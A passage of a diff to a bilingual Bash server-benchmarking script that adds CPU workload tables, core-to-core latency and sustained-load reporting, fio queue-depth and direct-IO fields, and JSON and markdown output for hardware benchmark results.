+                        "$(pad_cols_left "Multi (NT)" 13)" \
+                        "$(pad_cols_left "Scaling" 13)" \
+                        "$(pad_cols_left "Core Eff" 13)"
+                fi
+
+                local comp_lbl_zh="代码编译 (C11/SSA)" comp_lbl_en="Code Compile (SSA)"
+                local fma_lbl_zh="浮点矩阵 (FP32 FMA)" fma_lbl_en="Dense FP32 (FMA)"
+                local aes_lbl_zh="密码认证 (AES-GCM)" aes_lbl_en="Auth Crypto (GCM)"
+                if [[ "$cp_fma_isa" == "Py-FP" ]]; then
+                    comp_lbl_zh="语法编译 (Py-AST)"; comp_lbl_en="AST Compile (Py)"
+                    fma_lbl_zh="浮点运算 (Py-FP64)"; fma_lbl_en="Scalar FP64 (Py)"
+                fi
+                if [[ "$cp_aes_isa" == "SHA256" ]]; then
+                    aes_lbl_zh="哈希摘要 (SHA-256)"; aes_lbl_en="Crypto Hash (SHA2)"
+                fi
+
+                local -a cpu_rows=(
+                    "compile|${comp_lbl_zh}|${comp_lbl_en}|${cp_comp_1t}|${cp_comp_nt}"
+                    "lz|字典压缩 (LZ-Dict)|Dict Codec (LZ77)|${cp_lz_1t}|${cp_lz_nt}"
+                    "fma|${fma_lbl_zh}|${fma_lbl_en}|${cp_fma_1t}|${cp_fma_nt}"
+                    "aes|${aes_lbl_zh}|${aes_lbl_en}|${cp_aes_1t}|${cp_aes_nt}"
+                )
+                local crow ck czh cen cv1 cvn d1 dn cratio ceff ceff_col fma_eff_num="0"
+                for crow in "${cpu_rows[@]}"; do
+                    IFS='|' read -r ck czh cen cv1 cvn <<<"$crow"
+                    [[ -z "$cv1" || -z "$cvn" ]] && continue
+                    case "$ck" in
+                        compile) d1="$(fmt_compile_rate "$cv1")"; dn="$(fmt_compile_rate "$cvn")" ;;
+                        fma)     d1="$(fmt_flops_rate "$cv1")";   dn="$(fmt_flops_rate "$cvn")" ;;
+                        *)       d1="$(fmt_rate_mbs "$cv1")";     dn="$(fmt_rate_mbs "$cvn")" ;;
+                    esac
+                    IFS='|' read -r cratio ceff ceff_tier < <(LC_ALL=C awk -v a="$cv1" -v b="$cvn" -v d="$eff_denom" 'BEGIN {
+                        if (a + 0 <= 0 || b + 0 <= 0) { printf "-|-|ok\n"; exit }
+                        r = (b + 0) / (a + 0)
+                        e = (r / (d + 0 > 0 ? d + 0 : 1)) * 100.0
+                        t = (e >= 70.0 ? "ok" : (e >= 45.0 ? "warn" : "low"))
+                        printf "%.2fx|%.1f%%|%s\n", r, e, t
+                    }')
+                    [[ "$ck" == "fma" ]] && fma_eff_num="${ceff%%%}"
+                    ceff_col="$Font_Green"
+                    [[ "$ceff_tier" == "warn" ]] && ceff_col="$Font_Yellow"
+                    [[ "$ceff_tier" == "low" ]]  && ceff_col="$Font_Red"
+                    printf "${Font_Cyan}%s${Font_Green}%s${Font_B}%s${Font_Suffix}${Font_Green}%s${ceff_col}%s${Font_Suffix}\n" \
+                        "$(pad_cols_right "$( ((cn)) && echo "$czh" || echo "$cen" )" 20)" \
+                        "$(pad_cols_left "$d1" 13)" \
+                        "$(pad_cols_left "$dn" 13)" \
+                        "$(pad_cols_left "$cratio" 13)" \
+                        "$(pad_cols_left "$ceff" 13)"
+                done
+
+                local c2c_raw c2c_col_k="" c2c_txt=""
+                c2c_raw=$(format_c2c_topology_line "$cn" "${cp_threads:-1}" "${cp_topo_auth:-0}" \
+                    "${cp_topo_ccds:-0}" "${cp_topo_nodes:-0}" \
+                    "$cp_c2c_smt" "$cp_c2c_ccd" "$cp_c2c_xccd" "$cp_c2c_numa" \
+                    "$cp_c2c_clusters" "$cp_c2c_near" "$cp_c2c_far" "$cp_c2c_min" "$cp_c2c_max")
+                if [[ -n "$c2c_raw" ]]; then
+                    IFS='|' read -r c2c_col_k c2c_txt <<<"$c2c_raw"
+                    local c2c_ansi="$Font_Green"
+                    [[ "$c2c_col_k" == "yellow" ]] && c2c_ansi="$Font_Yellow"
+                    if ((cn)); then
+                        print_s1_wrapped "核间延迟：      " "$c2c_txt" "$c2c_ansi" "" 1
+                    else
+                        print_s1_wrapped "Core-to-Core:       " "$c2c_txt" "$c2c_ansi" "" 1
+                    fi
+                fi
+
+                if [[ -n "$cp_fma_sust" ]]; then
+                    local sust_col="$Font_Green" sust_txt="" v_tag=""
+                    if LC_ALL=C awk -v s="$cp_fma_sust" 'BEGIN { exit !(s + 0 < 85.0) }'; then
+                        sust_col="$Font_Yellow"
+                        LC_ALL=C awk -v s="$cp_fma_sust" 'BEGIN { exit !(s + 0 < 65.0) }' && sust_col="$Font_Red"
+                        ((cn)) && v_tag="触发降频/限流" || v_tag="Throttled"
+                    elif [[ $is_dedicated -eq 0 && "${cp_threads:-1}" -ge 2 ]] 2>/dev/null; then
+                        if LC_ALL=C awk -v e="${fma_eff_num:-0}" 'BEGIN { exit !(e + 0 >= 78.0) }'; then
+                            ((cn)) && v_tag="独享物理核级" || v_tag="Dedicated-Core"
+                        elif LC_ALL=C awk -v e="${fma_eff_num:-0}" 'BEGIN { exit !(e + 0 >= 45.0) }'; then
+                            ((cn)) && v_tag="SMT超线程共享" || v_tag="SMT-Shared"
+                        else
+                            sust_col="$Font_Yellow"
+                            ((cn)) && v_tag="算力争抢/受限" || v_tag="Contended"
+                        fi
+                    fi
+                    local clk_part_zh="" clk_part_en=""
+                    if [[ $has_hw_cpufreq -eq 0 && "$cp_clk_1t" =~ ^[0-9]+$ && "$cp_clk_nt" =~ ^[0-9]+$ && "${cp_threads:-1}" -ge 2 ]] && ((cp_clk_1t >= 200 && cp_clk_nt >= 200)); then
+                        clk_part_zh=" · 单/全核 ${cp_clk_1t}/${cp_clk_nt} MHz"
+                        clk_part_en=" · 1T/NT ${cp_clk_1t}/${cp_clk_nt} MHz"
+                    elif [[ -n "$load_mhz" ]]; then
+                        clk_part_zh=" · 全核均频 ${load_mhz} MHz"
+                        clk_part_en=" · All-Core ${load_mhz} MHz"
+                    fi
+                    if ((cn)); then
+                        sust_txt="保持率 ${cp_fma_sust}%${clk_part_zh}${peak_watts:+ · 功耗 ${peak_watts}W}${v_tag:+ · ${v_tag}}"
+                        print_s1_wrapped "满载稳态：      " "$sust_txt" "$sust_col"
+                    else
+                        sust_txt="Steady ${cp_fma_sust}%${clk_part_en}${peak_watts:+ · ${peak_watts}W}${v_tag:+ · ${v_tag}}"
+                        print_s1_wrapped "Sustained Load:     " "$sust_txt" "$sust_col"
+                    fi
+                fi
+            else
+                if ((cn)); then
+                    print_s1_wrapped "测试状态：      " "跳过或不可用 (${cp_st:-unavailable})" "$Font_Yellow"
+                else
+                    print_s1_wrapped "Status:             " "Skipped / Unavailable (${cp_st:-unavailable})" "$Font_Yellow"
+                fi
+            fi
+        fi
+
+        # Section 7: Geekbench 5 (Strict 16 + 48 col pixel-aligned blocks & objective tiers)
+        if [[ $SKIP_GB5 -eq 0 ]]; then
+            sec_idx=$((sec_idx + 1))
+            local gb_cn_n
+            gb_cn_n=$(hw_cn_sec_num "$sec_idx")
+            if ((cn)); then
+                print_section_header "${gb_cn_n}、Geekbench 5"
+            else
+                print_section_header "${sec_idx}. Geekbench 5"
             fi
             if [[ "$gb_single" =~ ^[0-9]+$ && "$gb_multi" =~ ^[0-9]+$ ]]; then
                 local s_tier m_tier gb_ratio=""
@@ -7124,7 +10401,11 @@ run_module_hardware() {
                     fi
                     render_perf_bar "单核得分：" "$gb_single" 900 1600 2600 "$s_tier"
                     render_perf_bar "多核得分：" "$gb_multi" 3000 10000 24000 "$m_tier"
-                    [[ -n "$gb_ratio" ]] && print_s1_wrapped "多核倍率：      " "${gb_ratio} (${cpu_cores}核 ${cpu_threads}线程${load_mhz:+ · 满载均频 ${load_mhz} MHz})" "$Font_Green"
+                    local gb_topo_zh="${cpu_threads} vCPU"
+                    if [[ $is_dedicated -eq 1 || ( "${cpu_cores:-0}" -gt 0 && "${cpu_cores:-0}" -lt "${cpu_threads:-1}" ) ]]; then
+                        gb_topo_zh="${cpu_cores}核 ${cpu_threads}线程"
+                    fi
+                    [[ -n "$gb_ratio" ]] && print_s1_wrapped "多核倍率：      " "${gb_ratio} (${gb_topo_zh}${load_mhz:+ · 满载均频 ${load_mhz} MHz})" "$Font_Green"
                     [[ -n "$gb_url" ]] && print_s1_wrapped "验证链接：      " "$gb_url" "$Font_Green"
                 else
                     printf "${Font_Cyan}Tier Scale:     ${Font_White}${Font_B}${Back_Red}     Entry      ${Back_Yellow}   Mainstream   ${Back_Green}    Flagship    ${Font_Suffix}\n"
@@ -7156,7 +10437,11 @@ run_module_hardware() {
                     fi
                     render_perf_bar "Single-Core:" "$gb_single" 900 1600 2600 "$s_tier"
                     render_perf_bar "Multi-Core:" "$gb_multi" 3000 10000 24000 "$m_tier"
-                    [[ -n "$gb_ratio" ]] && print_s1_wrapped "Multi Scaling:      " "${gb_ratio} (${cpu_cores}C/${cpu_threads}T${load_mhz:+ · Load ${load_mhz} MHz})" "$Font_Green"
+                    local gb_topo_en="${cpu_threads} vCPU"
+                    if [[ $is_dedicated -eq 1 || ( "${cpu_cores:-0}" -gt 0 && "${cpu_cores:-0}" -lt "${cpu_threads:-1}" ) ]]; then
+                        gb_topo_en="${cpu_cores}C/${cpu_threads}T"
+                    fi
+                    [[ -n "$gb_ratio" ]] && print_s1_wrapped "Multi Scaling:      " "${gb_ratio} (${gb_topo_en}${load_mhz:+ · Load ${load_mhz} MHz})" "$Font_Green"
                     [[ -n "$gb_url" ]] && print_s1_wrapped "Result URL:         " "$gb_url" "$Font_Green"
                 fi
             elif [[ -n "$gb_url" ]]; then
@@ -7206,9 +10491,7 @@ run_module_hardware() {
     fi
 
     if [[ $MODE_OUTPUT -eq 1 && "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]]; then
-        local svg_ext="${OUTPUT_FILE##*.}"
-        local svg_base="${OUTPUT_FILE%.*}"
-        render_report_svg "Server DeepProbe · Hardware & Benchmark" "${svg_base}_hw.${svg_ext}" <<<"$report_body"
+        render_report_svg "Server DeepProbe · Hardware & Benchmark" "$(svg_output_target_path hw)" 1 <<<"$report_body" || exit $?
     fi
 
     # ---------------- Build Structured HW_JSON ----------------
@@ -7245,7 +10528,14 @@ run_module_hardware() {
         local f_eng
         f_eng=$(kv_get "$f_kv" "engine")
         if [[ "$f_eng" == "fio" ]]; then
+            local f_qmix f_qseq
+            f_qmix=$(kv_get "$f_kv" "qd_mix"); [[ "$f_qmix" =~ ^[0-9]+$ ]] || f_qmix=16
+            f_qseq=$(kv_get "$f_kv" "qd_seq"); [[ "$f_qseq" =~ ^[0-9]+$ ]] || f_qseq=8
             jq -cn \
+                --arg ioeng "$(kv_get "$f_kv" "io_eng")" \
+                --arg dir_fl "$(kv_get "$f_kv" "direct")" \
+                --argjson qmix "$f_qmix" \
+                --argjson qseq "$f_qseq" \
                 --arg part "$(kv_get "$f_kv" "partition")" \
                 --arg grp "$(kv_get "$f_kv" "disk_group")" \
                 --arg med "$(kv_get "$f_kv" "media_tag")" \
@@ -7260,18 +10550,22 @@ run_module_hardware() {
                 --arg r_q16 "$(kv_get "$f_kv" "rw4k_qd16_r_kbs")" --arg w_q16 "$(kv_get "$f_kv" "rw4k_qd16_w_kbs")" --arg ri_q16 "$(kv_get "$f_kv" "rw4k_qd16_r_iops")" --arg wi_q16 "$(kv_get "$f_kv" "rw4k_qd16_w_iops")" \
                 --arg r_1m "$(kv_get "$f_kv" "seq1m_qd8_r_kbs")" --arg w_1m "$(kv_get "$f_kv" "seq1m_qd8_w_kbs")" --arg ri_1m "$(kv_get "$f_kv" "seq1m_qd8_r_iops")" --arg wi_1m "$(kv_get "$f_kv" "seq1m_qd8_w_iops")" \
                 '{
-                    engine: "fio", partition: $part, diskGroup: (if $grp=="" then null else $grp end),
+                    engine: "fio", ioEngine: (if $ioeng=="" then "libaio" else $ioeng end),
+                    directIO: ($dir_fl != "0"), mixQueueDepth: $qmix, seqQueueDepth: $qseq,
+                    partition: $part, diskGroup: (if $grp=="" then null else $grp end),
                     mediaTag: (if $med=="" then null else $med end), filesystem: $fs,
                     mount: (if $mnt=="" then null else $mnt end), fileSizeMB: ($sz|tonumber? // null),
                     trimSupported: (if $trim=="1" then true elif $trim=="0" then false else null end),
                     scheduler: (if $sched=="" then null else $sched end),
                     burstBucketThrottled: ($burst == "1"),
-                    workloads: {
-                        "randread_4k_qd1":     { readKBps: ($r_qd1|tonumber? // 0), readIOPS: ($ri_qd1|tonumber? // 0), latencyUs: ($rl_qd1|tonumber? // 0) },
-                        "randwrite_4k_qd1":    { writeKBps: ($w_qd1|tonumber? // 0), writeIOPS: ($wi_qd1|tonumber? // 0), latencyUs: ($wl_qd1|tonumber? // 0) },
-                        "randrw_70_30_4k_qd16":{ readKBps: ($r_q16|tonumber? // 0), writeKBps: ($w_q16|tonumber? // 0), readIOPS: ($ri_q16|tonumber? // 0), writeIOPS: ($wi_q16|tonumber? // 0) },
-                        "seqrw_1m_qd8":        { readKBps: ($r_1m|tonumber? // 0),  writeKBps: ($w_1m|tonumber? // 0),  readIOPS: ($ri_1m|tonumber? // 0),  writeIOPS: ($wi_1m|tonumber? // 0) }
-                    }
+                    workloads: (
+                        {
+                            "randread_4k_qd1":  { queueDepth: 1, readKBps: ($r_qd1|tonumber? // 0), readIOPS: ($ri_qd1|tonumber? // 0), latencyUs: ($rl_qd1|tonumber? // 0) },
+                            "randwrite_4k_qd1": { queueDepth: 1, writeKBps: ($w_qd1|tonumber? // 0), writeIOPS: ($wi_qd1|tonumber? // 0), latencyUs: ($wl_qd1|tonumber? // 0) }
+                        }
+                        + { ("randrw_70_30_4k_qd" + ($qmix|tostring)): { queueDepth: $qmix, readKBps: ($r_q16|tonumber? // 0), writeKBps: ($w_q16|tonumber? // 0), readIOPS: ($ri_q16|tonumber? // 0), writeIOPS: ($wi_q16|tonumber? // 0) } }
+                        + { ("seqrw_1m_qd" + ($qseq|tostring)):        { queueDepth: $qseq, readKBps: ($r_1m|tonumber? // 0),  writeKBps: ($w_1m|tonumber? // 0),  readIOPS: ($ri_1m|tonumber? // 0),  writeIOPS: ($wi_1m|tonumber? // 0) } }
+                    )
                 }'
         elif [[ "$f_eng" == "dd" ]]; then
             jq -cn \
@@ -7303,6 +10597,63 @@ run_module_hardware() {
         )
     fi
 
+    local cpu_deep_json="null"
+    if [[ $SKIP_CPUBENCH -eq 0 && "$cp_st" == "ok" ]]; then
+        local json_eff_d="${cp_threads:-${cpu_threads:-1}}"
+        if [[ $is_container -eq 0 && "${cp_threads:-0}" -ge "${cpu_threads:-1}" ]] && \
+           [[ $is_dedicated -eq 1 || ( "${cpu_cores:-0}" -gt 0 && "${cpu_cores:-0}" -lt "${cpu_threads:-1}" ) ]]; then
+            json_eff_d="${cpu_cores:-1}"
+        else
+            json_eff_d="${cp_threads:-${cpu_threads:-1}}"
+        fi
+        ((json_eff_d < 1)) && json_eff_d=1
+        cpu_deep_json=$(jq -cn \
+            --arg eng "$cp_eng" \
+            --arg thr "$cp_threads" \
+            --argjson denom "$json_eff_d" \
+            --arg fma_isa "$cp_fma_isa" \
+            --arg aes_isa "$cp_aes_isa" \
+            --arg c1 "$cp_comp_1t" --arg cn_v "$cp_comp_nt" \
+            --arg z1 "$cp_lz_1t"   --arg zn_v "$cp_lz_nt" \
+            --arg f1 "$cp_fma_1t"  --arg fn_v "$cp_fma_nt" --arg fp_v "$cp_fma_peak" --arg fs_v "$cp_fma_sust" \
+            --arg a1 "$cp_aes_1t"  --arg an_v "$cp_aes_nt" \
+            --arg auth "$cp_topo_auth" --arg pkgs "$cp_topo_pkgs" --arg ccds "$cp_topo_ccds" --arg nodes "$cp_topo_nodes" \
+            --arg clust "$cp_c2c_clusters" --arg near "$cp_c2c_near" --arg far "$cp_c2c_far" \
+            --arg smt "$cp_c2c_smt" --arg ccd "$cp_c2c_ccd" --arg xccd "$cp_c2c_xccd" --arg numa "$cp_c2c_numa" \
+            --arg mn "$cp_c2c_min"  --arg p50 "$cp_c2c_p50" --arg mx "$cp_c2c_max" \
+            'def sc(a; b): if (a|tonumber? // 0) > 0 and (b|tonumber? // 0) > 0 then (((b|tonumber) / (a|tonumber)) * 100 | round / 100) else null end;
+             def ef(a; b; d): if (a|tonumber? // 0) > 0 and (b|tonumber? // 0) > 0 and d > 0 then ((((b|tonumber) / (a|tonumber)) / d) * 1000 | round / 10) else null end;
+             def nz(x): if (x|tonumber? // 0) > 0 then (x|tonumber) else null end;
+             {
+                 engine: $eng,
+                 threads: ($thr|tonumber? // 1),
+                 fmaIsa: (if $fma_isa=="" then null else $fma_isa end),
+                 aesIsa: (if $aes_isa=="" then null else $aes_isa end),
+                 workloads: {
+                     compileC11Ssa: { algorithm: (if $fma_isa=="Py-FP" then "Py-AST" else "C11-SSA" end), singleKlocPerSec: nz($c1), multiKlocPerSec: nz($cn_v), scalingRatio: sc($c1; $cn_v), coreEfficiencyPct: ef($c1; $cn_v; $denom) },
+                     dictCodecLz77: { singleMBps: nz($z1), multiMBps: nz($zn_v), scalingRatio: sc($z1; $zn_v), coreEfficiencyPct: ef($z1; $zn_v; $denom) },
+                     denseFp32Fma:  { algorithm: (if $fma_isa=="" then "Scalar" else $fma_isa end), singleGflops: nz($f1), multiGflops: nz($fn_v), peakGflops: nz($fp_v), scalingRatio: sc($f1; $fn_v), coreEfficiencyPct: ef($f1; $fn_v; $denom), sustainedRetentionPct: nz($fs_v) },
+                     authCryptoGcm: { algorithm: (if $aes_isa=="SHA256" then "SHA-256" else "AES-256-GCM" end), singleMBps: nz($a1), multiMBps: nz($an_v), scalingRatio: sc($a1; $an_v), coreEfficiencyPct: ef($a1; $an_v; $denom) }
+                 },
+                 coreToCoreLatencyNs: {
+                     authenticTopology: ($auth == "1"),
+                     packages: ($pkgs|tonumber? // null),
+                     ccds: ($ccds|tonumber? // null),
+                     numaNodes: ($nodes|tonumber? // null),
+                     clusters: nz($clust),
+                     smt: nz($smt),
+                     intraCcd: nz($ccd),
+                     crossCcd: nz($xccd),
+                     crossNuma: nz($numa),
+                     nearClusterMean: nz($near),
+                     farClusterMean: nz($far),
+                     min: nz($mn),
+                     median: nz($p50),
+                     max: nz($mx)
+                 }
+             }')
+    fi
+
     HW_JSON=$(jq -cn \
         --arg ver "$HW_MOD_VERSION" \
         --arg img "$HW_IMG_URL" \
@@ -7329,16 +10680,22 @@ run_module_hardware() {
         --arg peak_t "$peak_temp" \
         --arg peak_w "$peak_watts" \
         --arg load_m "$load_mhz" \
+        --arg clk_1t "$cp_clk_1t" \
+        --arg clk_nt "$cp_clk_nt" \
         --argjson mem_tot_kb "$mem_tot_kb" \
         --argjson swap_tot_kb "$swap_tot_kb" \
         --arg ecc "$ecc_type" \
         --arg dimm "$dimm_sum" \
         --arg mw "$mem_w" --arg mr "$mem_r" --arg mc "$mem_c" --arg ml "$mem_lat" --arg mws "$mem_ws_mb" \
         --arg ml1 "$mem_l1" --arg ml2 "$mem_l2" --arg ml3 "$mem_l3" \
+        --arg st_ws "$([[ $SKIP_MEMBENCH -eq 0 ]] && printf '%s' "$cp_st_ws" || true)" \
+        --arg st_1t "$([[ $SKIP_MEMBENCH -eq 0 ]] && printf '%s' "$cp_stream_1t" || true)" \
+        --arg st_nt "$([[ $SKIP_MEMBENCH -eq 0 ]] && printf '%s' "$cp_stream_nt" || true)" \
         --arg raid "$raid_summary" \
         --argjson disks "$disks_json" \
         --argjson fio "$fio_json" \
         --argjson fio_arr "$fio_arr_json" \
+        --argjson cpu_deep "$cpu_deep_json" \
         --arg gb_s "$gb_single" --arg gb_m "$gb_multi" --arg gb_u "$gb_url" --arg gb_src "$gb_src" \
         '{
             version: $ver,
@@ -7362,7 +10719,9 @@ run_module_hardware() {
                 physicalCores: $cores, threads: $threads,
                 idleTempC: ($idle_t|tonumber? // null), peakTempC: ($peak_t|tonumber? // null),
                 peakPowerWatts: ($peak_w|tonumber? // null),
-                sustainedLoadMHz: ($load_m|tonumber? // null)
+                sustainedLoadMHz: ($load_m|tonumber? // null),
+                measuredSingleCoreMHz: (if ($clk_1t|tonumber? // 0) >= 200 then ($clk_1t|tonumber) else null end),
+                measuredMultiCoreMHz: (if ($clk_nt|tonumber? // 0) >= 200 then ($clk_nt|tonumber) else null end)
             },
             memory: {
                 totalKB: $mem_tot_kb, swapTotalKB: $swap_tot_kb,
@@ -7373,6 +10732,9 @@ run_module_hardware() {
                     readMBps: ($mr|tonumber? // null),
                     writeMBps: ($mw|tonumber? // null),
                     copyMBps: ($mc|tonumber? // null),
+                    streamWorkingSetMB: (if ($st_ws|tonumber? // 0) > 0 then ($st_ws|tonumber) else null end),
+                    streamSingleMBps: (if ($st_1t|tonumber? // 0) > 0 then ($st_1t|tonumber) else null end),
+                    streamMultiMBps: (if ($st_nt|tonumber? // 0) > 0 then ($st_nt|tonumber) else null end),
                     latencyNs: ($ml|tonumber? // null),
                     l1LatencyNs: ($ml1|tonumber? // null),
                     l2LatencyNs: ($ml2|tonumber? // null),
@@ -7385,6 +10747,7 @@ run_module_hardware() {
                 benchmark: $fio,
                 benchmarks: $fio_arr
             },
+            cpuDeepBenchmark: $cpu_deep,
             geekbench5: {
                 singleCore: ($gb_s|tonumber? // null),
                 multiCore: ($gb_m|tonumber? // null),
@@ -7466,6 +10829,7 @@ run_module_hardware() {
                     local hl_md="${d_hlth:--}"
                     [[ "$d_hlth" == "PASSED" ]] && hl_md="✅ PASSED"
                     [[ "$d_hlth" == "FAILED" ]] && hl_md="❌ FAILED"
+                    [[ "$d_hlth" == "DISABLED" ]] && hl_md="⚠️ DISABLED"
                     [[ -n "$d_life" ]] && hl_md+=" (${d_life}%)"
                     local poh_md="${d_poh:+-}"
                     [[ "$d_poh" =~ ^[0-9]+$ ]] && poh_md="${d_poh}h${d_cyc:+ (${d_cyc}x)}"
@@ -7485,60 +10849,140 @@ run_module_hardware() {
             fi
         fi
 
-        # FIO Markdown Table (for -I offline fallback)
-        if [[ $SKIP_FIO -eq 0 && "$fio_eng" == "fio" ]]; then
-            if ((cn)); then
-                printf "### 1.3 FIO 磁盘 I/O 基准 (%s MB)\n\n" "${fio_sz:-512}"
-                printf "| 测试项目 | 读取速度 | 写入速度 | 总 IOPS | 平均延迟 |\n"
-                printf "| :--- | :---: | :---: | :---: | :---: |\n"
-            else
-                printf "### 1.3 FIO Disk I/O Benchmark (%s MB)\n\n" "${fio_sz:-512}"
-                printf "| Workload | Read BW | Write BW | Total IOPS | Latency |\n"
-                printf "| :--- | :---: | :---: | :---: | :---: |\n"
-            fi
-            local -a md_fio_rows=(
-                "r4k_qd1|4K 单线程读 (QD1)|4K RandRead (QD1)|R"
-                "w4k_qd1|4K 单线程写 (QD1)|4K RandWrite (QD1)|W"
-                "rw4k_qd16|4K 混合并发 (QD16)|4K Mix 7:3 (QD16)|RW"
-                "seq1m_qd8|1M 顺序读写 (QD8)|1M SeqRW (QD8)|RW"
-            )
-            local frow fk fzh fen fmode rk wk ri wi rl wl r_d w_d io_d lat_s
-            for frow in "${md_fio_rows[@]}"; do
-                IFS='|' read -r fk fzh fen fmode <<<"$frow"
-                rk=$(kv_get "$dir/fio.kv" "${fk}_r_kbs")
-                wk=$(kv_get "$dir/fio.kv" "${fk}_w_kbs")
-                ri=$(kv_get "$dir/fio.kv" "${fk}_r_iops")
-                wi=$(kv_get "$dir/fio.kv" "${fk}_w_iops")
-                rl=$(kv_get "$dir/fio.kv" "${fk}_r_lat_us")
-                wl=$(kv_get "$dir/fio.kv" "${fk}_w_lat_us")
-                [[ -z "$rk" && -z "$wk" ]] && continue
-                if [[ "$fmode" == "R" ]]; then
-                    r_d="$(fmt_rate_kbs "$rk")"; w_d="-"; io_d="$(fmt_iops "$ri")"
-                    lat_s=$(awk -v m="${rl:-0}" 'BEGIN{if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m}')
-                elif [[ "$fmode" == "W" ]]; then
-                    r_d="-"; w_d="$(fmt_rate_kbs "$wk")"; io_d="$(fmt_iops "$wi")"
-                    lat_s=$(awk -v m="${wl:-0}" 'BEGIN{if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m}')
-                else
-                    r_d="$(fmt_rate_kbs "$rk")"; w_d="$(fmt_rate_kbs "$wk")"
-                    io_d="$(fmt_iops "$(awk -v a="${ri:-0}" -v b="${wi:-0}" 'BEGIN{printf "%.1f",a+b}')")"
-                    lat_s=$(awk -v a="${rl:-0}" -v b="${wl:-0}" 'BEGIN{m=(a+b)/2.0;if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m}')
+        # FIO / dd Markdown Table (for -I offline fallback, supporting multi-disk & dynamic QD/direct=0)
+        if [[ $SKIP_FIO -eq 0 && ( "$fio_eng" == "fio" || "$fio_eng" == "dd" ) ]]; then
+            local md_f_idx=1
+            for ((md_f_idx = 1; md_f_idx <= fio_cnt; md_f_idx++)); do
+                local md_kv="$dir/fio_${md_f_idx}.kv"
+                [[ -f "$md_kv" ]] || md_kv="$dir/fio.kv"
+                local md_eng md_sz md_qmix md_qseq md_dir md_grp
+                md_eng=$(kv_get "$md_kv" "engine")
+                md_sz=$(kv_get "$md_kv" "size_mb")
+                md_grp=$(kv_get "$md_kv" "disk_group")
+                md_qmix=$(kv_get "$md_kv" "qd_mix"); [[ "$md_qmix" =~ ^[0-9]+$ ]] || md_qmix=16
+                md_qseq=$(kv_get "$md_kv" "qd_seq"); [[ "$md_qseq" =~ ^[0-9]+$ ]] || md_qseq=8
+                md_dir=$(kv_get "$md_kv" "direct")
+                if [[ "$md_eng" == "fio" ]]; then
+                    if ((cn)); then
+                        printf "### 1.3%s FIO 磁盘 I/O 基准 (%s · %s)%s\n\n" \
+                            "$( ((fio_cnt > 1)) && printf ".%d" "$md_f_idx" || true )" "${md_grp:-disk}" "$(fmt_fio_size_mb "${md_sz:-512}")" \
+                            "$( [[ "$md_dir" == "0" ]] && printf " ⚠️ direct=0 缓存模式" || true )"
+                        printf "| 测试项目 | 读取速度 | 写入速度 | 总 IOPS | 平均延迟 |\n"
+                        printf "| :--- | :---: | :---: | :---: | :---: |\n"
+                    else
+                        printf "### 1.3%s FIO Disk I/O Benchmark (%s · %s)%s\n\n" \
+                            "$( ((fio_cnt > 1)) && printf ".%d" "$md_f_idx" || true )" "${md_grp:-disk}" "$(fmt_fio_size_mb "${md_sz:-512}")" \
+                            "$( [[ "$md_dir" == "0" ]] && printf " ⚠️ direct=0 buffered" || true )"
+                        printf "| Workload | Read BW | Write BW | Total IOPS | Latency |\n"
+                        printf "| :--- | :---: | :---: | :---: | :---: |\n"
+                    fi
+                    local -a md_fio_rows=(
+                        "r4k_qd1|4K 单线程读 (QD1)|4K RandRead (QD1)|R"
+                        "w4k_qd1|4K 单线程写 (QD1)|4K RandWrite (QD1)|W"
+                        "rw4k_qd16|4K 混合并发 (QD${md_qmix})|4K Mix 7:3 (QD${md_qmix})|RW"
+                        "seq1m_qd8|1M 顺序读写 (QD${md_qseq})|1M SeqRW (QD${md_qseq})|RW"
+                    )
+                    local frow fk fzh fen fmode rk wk ri wi rl wl r_d w_d io_d lat_s
+                    for frow in "${md_fio_rows[@]}"; do
+                        IFS='|' read -r fk fzh fen fmode <<<"$frow"
+                        rk=$(kv_get "$md_kv" "${fk}_r_kbs")
+                        wk=$(kv_get "$md_kv" "${fk}_w_kbs")
+                        ri=$(kv_get "$md_kv" "${fk}_r_iops")
+                        wi=$(kv_get "$md_kv" "${fk}_w_iops")
+                        rl=$(kv_get "$md_kv" "${fk}_r_lat_us")
+                        wl=$(kv_get "$md_kv" "${fk}_w_lat_us")
+                        [[ -z "$rk" && -z "$wk" ]] && continue
+                        if [[ "$fmode" == "R" ]]; then
+                            r_d="$(fmt_rate_kbs "$rk")"; w_d="-"; io_d="$(fmt_iops "$ri")"
+                            lat_s=$(awk -v m="${rl:-0}" 'BEGIN{if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m}')
+                        elif [[ "$fmode" == "W" ]]; then
+                            r_d="-"; w_d="$(fmt_rate_kbs "$wk")"; io_d="$(fmt_iops "$wi")"
+                            lat_s=$(awk -v m="${wl:-0}" 'BEGIN{if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m}')
+                        else
+                            r_d="$(fmt_rate_kbs "$rk")"; w_d="$(fmt_rate_kbs "$wk")"
+                            io_d="$(fmt_iops "$(awk -v a="${ri:-0}" -v b="${wi:-0}" 'BEGIN{printf "%.1f",a+b}')")"
+                            lat_s=$(awk -v a="${rl:-0}" -v b="${wl:-0}" -v ia="${ri:-0}" -v ib="${wi:-0}" 'BEGIN{
+                                tot = (ia + 0) + (ib + 0)
+                                m = (tot > 0 ? ((ia + 0)*(a + 0) + (ib + 0)*(b + 0)) / tot : (a + b) / 2.0)
+                                if(m<=0)printf "-";else if(m>=1000)printf "%.2f ms",m/1000.0;else printf "%.0f µs",m
+                            }')
+                        fi
+                        printf "| **%s** | %s | %s | **%s** | %s |\n" \
+                            "$( ((cn)) && echo "$fzh" || echo "$fen" )" "$r_d" "$w_d" "$io_d" "$lat_s"
+                    done
+                    printf "\n"
+                elif [[ "$md_eng" == "dd" ]]; then
+                    local md_dw md_dr
+                    md_dw=$(kv_get "$md_kv" "dd_write_mbs")
+                    md_dr=$(kv_get "$md_kv" "dd_read_mbs")
+                    if ((cn)); then
+                        printf "### 1.3%s 磁盘顺序读写 (dd · %s)\n\n- 读取：**%s** · 写入：**%s**\n\n" \
+                            "$( ((fio_cnt > 1)) && printf ".%d" "$md_f_idx" || true )" "${md_grp:-disk}" "$(fmt_rate_mbs "$md_dr")" "$(fmt_rate_mbs "$md_dw")"
